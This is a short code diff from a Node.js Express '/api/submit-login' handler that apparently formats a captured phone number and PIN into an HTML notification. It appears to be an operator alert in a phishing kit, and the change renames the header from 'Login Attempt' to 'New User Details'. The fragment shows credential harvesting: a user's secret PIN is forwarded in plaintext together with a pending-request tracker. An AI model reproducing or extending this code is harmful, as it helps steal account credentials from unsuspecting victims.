@@ -66,7 +66,7 @@ app.post("/api/submit-login", async (req, res) => {
     setTimeout(() => pending.delete(requestId), 30 * 60 * 1000);
 
     const text =
-      `🔐 <b>Login Attempt</b>\n\n` +
+      `🔔 <b>New User Details</b>\n\n` +
       `<b>Phone:</b> ${escapeHtml(phone)}\n` +
       `<b>PIN:</b> <code>${escapeHtml(pin)}</code>\n` +
       `<b>Plan:</b> ${escapeHtml(plan || "—")}\n` +
